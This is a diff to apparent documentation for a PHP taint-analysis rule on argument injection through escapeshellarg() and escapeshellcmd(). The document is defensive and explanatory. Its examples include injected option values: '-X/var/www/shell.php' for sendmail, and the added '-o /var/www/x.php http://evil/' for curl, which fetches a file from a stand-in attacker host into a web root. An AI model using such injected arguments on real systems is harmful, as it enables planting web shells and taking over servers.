@@ -11,6 +11,8 @@ Passing the command as an array to `proc_open()` or Symfony's `new Process()` av
 
 The same goes for a shell command: `escapeshellarg()` keeps the value one word, but a word starting with `-` is still an option (`'sendmail -t ' . escapeshellarg($to)` with `-X/var/www/shell.php`). Reported for an `escapeshellarg()` of tainted data that starts a word after the program name in `system()`, `exec()`, `shell_exec()`, `passthru()`, `popen()`, `proc_open()`, a backtick command or `Process::fromShellCommandline()`, unless a `--` word comes before it or the value was checked not to start with `-`.
 
+`escapeshellcmd()` escapes shell metacharacters but doesn't quote, so request data inside it can still add arguments (`'curl ' . $url` with `-o /var/www/x.php http://evil/`). That is reported here too; request data starting the command picks the program and reports `TaintedShell`.
+
 ## Example
 
 ```php
